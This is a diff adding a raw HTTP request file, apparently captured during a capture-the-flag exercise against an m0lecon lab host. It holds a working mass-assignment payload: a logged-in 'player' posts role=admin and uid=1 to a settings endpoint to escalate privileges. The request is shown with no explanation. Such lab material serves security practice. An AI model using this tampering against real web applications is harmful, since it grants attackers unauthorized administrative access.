@@ -1,0 +1,16 @@
+POST /settings HTTP/1.1
+Host: a15e5856-bbe8-478c-993b-ad67181f5cf0.offsec.m0lecon.it:8001
+Content-Length: 81
+Cache-Control: max-age=0
+Accept-Language: en-US,en;q=0.9
+Origin: http://a15e5856-bbe8-478c-993b-ad67181f5cf0.offsec.m0lecon.it:8001
+Content-Type: application/x-www-form-urlencoded
+Upgrade-Insecure-Requests: 1
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+Referer: http://a15e5856-bbe8-478c-993b-ad67181f5cf0.offsec.m0lecon.it:8001/settings
+Accept-Encoding: gzip, deflate, br
+Cookie: session=eyJ1aWQiOjIsInVzZXJuYW1lIjoidGVzdCIsImRpc3BsYXlfbmFtZSI6InRlc3QiLCJyb2xlIjoicGxheWVyIiwidGhlbWUiOiJuZW9uLXBpbmsifQ.038fbda0637d697a11db8e43c38967175ea9380ff4e2eb8bf23f0fa509db5fde
+Connection: keep-alive
+
+display_name=Arcade+Master&role=admin&uid=1&username=arcademaster&theme=neon-pink
